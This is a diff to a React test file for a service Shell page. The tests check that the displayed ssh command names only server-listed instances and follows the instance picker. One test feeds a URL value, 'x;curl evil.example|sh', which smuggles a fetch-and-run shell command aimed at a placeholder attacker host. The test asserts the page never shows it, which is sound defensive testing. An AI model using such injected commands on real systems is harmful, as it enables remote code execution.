@@ -1,5 +1,6 @@
 import { beforeEach, describe, expect, it, vi } from "vitest";
 import { render, screen } from "@testing-library/react";
+import userEvent from "@testing-library/user-event";
 import {
   RouterProvider,
   createMemoryHistory,
@@ -22,26 +23,62 @@ vi.mock("@/features/services/hooks/use-server", () => ({
   useServer: () => serverState,
 }));
 
+// What useServiceInstances reads, and what it was asked for.
+const instances = vi.hoisted(() => ({
+  ids: [] as string[],
+  asked: vi.fn(),
+}));
+vi.mock("@/features/services/hooks/use-service-instances", () => ({
+  useServiceInstances: (id: string, options: { skip: boolean }) => {
+    instances.asked(id, options);
+    return {
+      listed: instances.ids.map((instance) => ({
+        id: instance,
+        acceptsShell: true,
+      })),
+      answered: !options.skip,
+      refetch: async () => undefined,
+    };
+  },
+}));
+
 // The real panel queries instances and opens a gateway WebSocket via Apollo;
 // those paths have their own tests. Here we only assert the page composes the
 // Web Shell alongside the SSH command.
 vi.mock("@/features/services/components/web-shell-panel", () => ({
   WebShellPanel: ({
     serviceId,
+    instance,
     shell,
   }: {
     serviceId: string;
+    instance: { selected: string | null; select: (id: string) => void };
     shell: { gate: { kind: string } };
   }) => (
-    <div data-testid="web-shell-terminal" data-shell={shell.gate.kind}>
+    <div
+      data-testid="web-shell-terminal"
+      data-shell={shell.gate.kind}
+      data-instance={instance.selected}
+    >
       {serviceId}
+      <button onClick={() => instance.select("srv-example-two")}>
+        pick two
+      </button>
     </div>
   ),
 }));
 
-function renderPage() {
+const onInstanceChange = vi.fn();
+
+function renderPage(instance?: string) {
   const rootRoute = createRootRoute({
-    component: () => <ServiceShellPage serviceId="srv-example" />,
+    component: () => (
+      <ServiceShellPage
+        serviceId="srv-example"
+        instance={instance}
+        onInstanceChange={onInstanceChange}
+      />
+    ),
   });
   const router = createRouter({
     routeTree: rootRoute,
@@ -59,6 +96,9 @@ beforeEach(() => {
     sshAddress: "srv-example@ssh.bex.co",
   } as ServiceView;
   serverState.loading = false;
+  instances.ids = ["srv-example-one"];
+  instances.asked.mockClear();
+  onInstanceChange.mockClear();
   vi.mocked(useShellGate).mockReturnValue({
     gate: { kind: "ready" },
     reason: undefined,
@@ -104,6 +144,62 @@ describe("service Shell page", () => {
     expect(
       screen.getByRole("link", { name: "Manage SSH public keys" }),
     ).toBeInTheDocument();
+  });
+});
+
+// w1/m691: Render's command names the URL's instance, which its Shell writes
+// only while several run. bex's names only an instance the server listed.
+describe("the Shell page's ssh command", () => {
+  it("names the selected instance of several, and follows the picker", async () => {
+    instances.ids = ["srv-example-one", "srv-example-two"];
+    renderPage("one");
+    expect(
+      await screen.findByText("ssh srv-example-one@ssh.bex.co"),
+    ).toBeInTheDocument();
+    await userEvent.click(screen.getByRole("button", { name: "pick two" }));
+    expect(
+      screen.getByText("ssh srv-example-two@ssh.bex.co"),
+    ).toBeInTheDocument();
+    expect(screen.getByTestId("web-shell-terminal")).toHaveAttribute(
+      "data-instance",
+      "srv-example-two",
+    );
+    expect(onInstanceChange).toHaveBeenLastCalledWith("two");
+  });
+
+  it.each([
+    ["one instance runs", ["srv-example-one"]],
+    ["none runs", []],
+  ])("names the service alone while %s", async (_, ids) => {
+    instances.ids = ids;
+    renderPage();
+    expect(
+      await screen.findByText("ssh srv-example@ssh.bex.co"),
+    ).toBeInTheDocument();
+  });
+
+  it("never holds text the URL made up", async () => {
+    instances.ids = ["srv-example-one", "srv-example-two"];
+    for (const made of ["x;curl evil.example|sh", "evil"]) {
+      const { unmount } = renderPage(made);
+      expect(
+        await screen.findByText("ssh srv-example-one@ssh.bex.co"),
+      ).toBeInTheDocument();
+      expect(screen.queryByText(/^ssh .*evil/)).toBeNull();
+      unmount();
+    }
+  });
+
+  it("reads no instances, and leaves the URL alone, on a service with no shell", async () => {
+    serverState.service = { ...serverState.service!, sshAddress: null };
+    renderPage("one");
+    expect(
+      await screen.findByText("Shell access isn't available"),
+    ).toBeInTheDocument();
+    expect(instances.asked).toHaveBeenLastCalledWith("srv-example", {
+      skip: true,
+    });
+    expect(onInstanceChange).not.toHaveBeenCalled();
   });
 });
 
